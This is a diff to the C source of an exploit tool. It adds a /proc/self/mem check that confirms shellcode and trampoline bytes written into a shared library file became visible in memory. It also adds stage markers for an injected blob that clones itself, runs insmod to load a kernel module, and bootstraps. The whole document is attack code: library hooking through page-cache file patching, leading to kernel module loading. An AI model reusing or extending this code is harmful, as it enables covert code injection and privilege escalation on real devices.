@@ -449,6 +449,38 @@ struct HookShell {
     char       *first_inst_copy;  /* 4-byte prologue pad near the end      */
 };
 
+/* Diagnostic: verify that bytes we patched into the file are actually
+ * visible in OUR process's memory view of the lib. The 32-bit linker
+ * zero-extends segment tails per-process (memset on MAP_PRIVATE), which
+ * can make page-cache patches invisible in already-loaded processes —
+ * this settles visibility live instead of guessing. */
+static void selfmap_check(const char *tag, const char *lib, uint64_t file_off)
+{
+    FILE *mf = fopen("/proc/self/maps", "r");
+    if (!mf) return;
+    char line[512];
+    while (fgets(line, sizeof(line), mf)) {
+        unsigned long start, end, off;
+        char perms[8];
+        if (sscanf(line, "%lx-%lx %7s %lx", &start, &end, perms, &off) != 4)
+            continue;
+        if (!strchr(perms, 'x') || !strstr(line, lib)) continue;
+        if (file_off < off || file_off >= off + (end - start)) continue;
+        uint64_t vaddr = start + (file_off - off);
+        int mfd = open("/proc/self/mem", O_RDONLY);
+        if (mfd < 0) { printf("selfmap %s: open /proc/self/mem failed\n", tag); break; }
+        uint8_t mem[16] = {0};
+        ssize_t n = pread(mfd, mem, sizeof(mem), (off_t)vaddr);
+        close(mfd);
+        printf("selfmap %s: file+%llx -> vaddr %llx read %zd:", tag,
+               (unsigned long long)file_off, (unsigned long long)vaddr, n);
+        for (ssize_t i = 0; i < n; i++) printf(" %02x", mem[i]);
+        printf("\n");
+        break;
+    }
+    fclose(mf);
+}
+
 static int patch_hook(const char *lib, const char *sym,
                       const struct HookShell *shells, int nshells,
                       struct PatchRestore *restore) {
@@ -580,6 +612,7 @@ static int patch_hook(const char *lib, const char *sym,
     int ret = patch_file_cbc(lib, buf, padded, shell_off, 0);
     free(buf);
     if (ret) { printf("patch: %s shellcode patch failed: %d\n", lib, ret); return ret; }
+    selfmap_check("shell", lib, shell_off);
 
     int pos = (int)(hook_off & 15);
     uint8_t blk[16];
@@ -588,6 +621,7 @@ static int patch_hook(const char *lib, const char *sym,
     printf("patch: %s <- trampoline (16 bytes)\n", lib);
     int ret2 = patch_file_cbc(lib, (char *)blk, 16, (off64_t)aligned, 0);
     if (ret2) printf("patch: %s trampoline patch failed: %d\n", lib, ret2);
+    else selfmap_check("hook", lib, aligned);
     return ret2;
 }
 
@@ -755,6 +789,11 @@ static int exploit(void) {
         int         rc;
     } markers[] = {
         { "/dev/df",    "libc++: loading custom module",                    -1 },
+        { "/dev/dfp0",  "blob: init entered shellcode",                     -1 },
+        { "/dev/dfp1",  "blob: mutex /dev/df created",                      -1 },
+        { "/dev/dfp2",  "blob: clone parent returning",                     -1 },
+        { "/dev/dfp3",  "blob: grandchild execve insmod",                   -1 },
+        { "/dev/dfp4",  "blob: mutex exists, replaying window",             -1 },
         { "/dev/dfm0",  "kernel module: launching bootstrap",               -1 },
         { "/dev/dfm1",  "bootstrap: loading app preferences file",          -1 },
         { "/dev/dfme0", "bootstrap: ERROR - reading prefs failed",           1 },
